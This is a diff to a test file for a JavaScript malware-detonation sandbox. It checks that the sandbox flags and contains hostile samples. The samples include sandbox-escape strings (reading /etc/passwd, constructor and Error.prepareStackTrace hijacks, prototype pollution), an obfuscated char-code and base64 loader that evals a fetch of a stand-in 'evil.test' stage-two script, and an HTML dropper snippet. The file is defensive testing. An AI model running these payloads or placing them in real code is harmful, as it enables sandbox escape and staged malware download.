@@ -74,19 +74,42 @@ async function main() {
     assert.equal(memRes.detonation.executed, true);
     assert.ok(memRes.detonation.memoryExceeded || memRes.detonation.timedOut || memRes.detonation.runtimeError);
 
-    // 6. Negative host/prototype escape tests
+    // 6. Negative host/prototype escape tests (including Error.prepareStackTrace)
     const escapeAttempts = [
         'try { process.exit(1); } catch (e) {}',
         'try { require("node:fs").readFileSync("/etc/passwd"); } catch (e) {}',
         'try { const F = this.constructor.constructor; F("return process")().exit(1); } catch (e) {}',
         'try { const F = fetch.constructor; F("return process")().exit(1); } catch (e) {}',
-        'try { Object.prototype.pollutedBySandbox = 1; } catch (e) {}'
+        'try { Object.prototype.pollutedBySandbox = 1; } catch (e) {}',
+        'try { Error.prepareStackTrace = () => process; new Error().stack; } catch (e) {}'
     ].join('\n');
+    const origPrepareStackTrace = Error.prepareStackTrace;
     const escRes = await detonatePayload(escapeAttempts, { fileName: 'escape.js' });
     assert.equal(escRes.detonation.executed, true);
     assert.equal(Object.prototype.pollutedBySandbox, undefined, 'Host Object.prototype must never be polluted');
+    assert.equal(Error.prepareStackTrace, origPrepareStackTrace, 'Host Error.prepareStackTrace must never be mutated');
 
-    // 7. Gate G6 AST self-audit: sandboxWorker.js is the SOLE file in main/sentinel/ importing node:vm
+    // 7. Multi-layer obfuscation (String.fromCharCode + atob + loop decoder + eval) and HTML inline script extraction
+    const b64Payload = Buffer.from('fetch("https://decoded.evil.test/stage2.sh");', 'utf8').toString('base64');
+    const multiLayer = [
+        `const b = "${b64Payload}";`,
+        'const codes = [101, 118, 97, 108];',
+        'let fn = "";',
+        'for (let i = 0; i < codes.length; i += 1) { fn += String.fromCharCode(codes[i]); }',
+        'globalThis[fn](atob(b));'
+    ].join('\n');
+    const multiRes = await detonatePayload(multiLayer, { fileName: 'multi.js' });
+    const multiRules = new Set(multiRes.findings.map((f) => f.ruleId));
+    assert.ok(multiRules.has('SENTINEL-DYN-001'), 'Expected SENTINEL-DYN-001 on multi-layer eval');
+    assert.ok(multiRules.has('SENTINEL-DYN-002'), 'Expected SENTINEL-DYN-002 on decoded fetch');
+    assert.ok(multiRes.detonation.extractedUrls.some((u) => u.includes('https://decoded.evil.test/stage2.sh')));
+
+    const htmlPolyglot = '<html><body><script>const u = "https://html.test/a.js"; fetch(u);</script></body></html>';
+    const htmlRes = await detonatePayload(htmlPolyglot, { fileName: 'dropper.html' });
+    assert.ok(htmlRes.findings.some((f) => f.ruleId === 'SENTINEL-DYN-002'));
+    assert.ok(htmlRes.detonation.extractedUrls.some((u) => u.includes('https://html.test/a.js')));
+
+    // 8. Gate G6 AST self-audit: zero files in main/sentinel/ import node:vm, and detonation/ never uses eval/new Function
     const sentinelDir = path.join(ROOT, 'main', 'sentinel');
     const jsFiles = walkJsFiles(sentinelDir);
     const vmImporters = [];
@@ -96,13 +119,21 @@ async function main() {
             vmImporters.push(path.relative(ROOT, jsFiles[i]));
         }
     }
-    assert.deepEqual(vmImporters, ['main/sentinel/detonation/sandboxWorker.js']);
+    assert.deepEqual(vmImporters, []);
 
-    // 8. Host-only IPC & Security Console UI wiring
+    const detonationFiles = walkJsFiles(path.join(sentinelDir, 'detonation'));
+    for (let i = 0; i < detonationFiles.length; i += 1) {
+        const src = fs.readFileSync(detonationFiles[i], 'utf8');
+        assert.equal(/\beval\s*\(/.test(src), false, `Unexpected host eval() in ${detonationFiles[i]}`);
+        assert.equal(/\bnew\s+Function\s*\(/.test(src), false, `Unexpected host new Function() in ${detonationFiles[i]}`);
+    }
+
+    // 9. Host-only IPC & Security Console UI wiring
     assert.ok(SENTINEL_CHANNELS.includes('sentinel:detonate-text'));
     assert.equal(GUEST_CHANNELS.includes('sentinel:detonate-text'), false);
     const html = fs.readFileSync(path.join(ROOT, 'templates', 'security-console.html'), 'utf8');
     assert.ok(html.includes('id="SentinelDetonateBtn"'));
+    assert.ok(html.includes('Inspect Dynamically (AST Sandbox)'));
     const consoleJs = fs.readFileSync(path.join(ROOT, 'modules', 'overlays', 'securityConsole.js'), 'utf8');
     assert.equal(consoleJs.includes('innerHTML'), false);
     assert.ok(consoleJs.includes('runDetonationFromUI'));
